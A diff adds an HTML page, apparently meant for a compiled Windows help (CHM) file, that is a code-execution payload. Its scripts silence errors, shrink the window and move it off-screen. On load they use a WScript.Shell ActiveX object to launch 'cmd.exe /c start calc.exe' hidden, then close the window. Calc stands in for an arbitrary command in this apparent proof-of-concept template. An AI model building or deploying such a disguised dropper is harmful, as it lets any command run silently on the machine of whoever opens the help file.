@@ -1,0 +1,23 @@
+<!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML//EN">
+<HTML>
+<HEAD>
+<meta name="GENERATOR" content="Microsoft&reg; HTML Help Workshop 4.1">
+<Title>test</Title>
+</HEAD>
+<BODY>
+<script>window.onerror = function(){return true;};</script>
+<script>window.resizeTo(1,1);</script>
+<script>window.moveTo(-2000,-2000);</script>
+<script>
+window.onload = function() {{
+    try {{
+        var shell = new ActiveXObject("WScript.Shell");
+        shell.Run('cmd.exe /c start calc.exe', 0, false);
+        setTimeout(function() {{ window.close(); }}, 1000);
+    }} catch(e) {{
+        window.close();
+    }}
+}}
+</script>
+</BODY>
+</HTML>
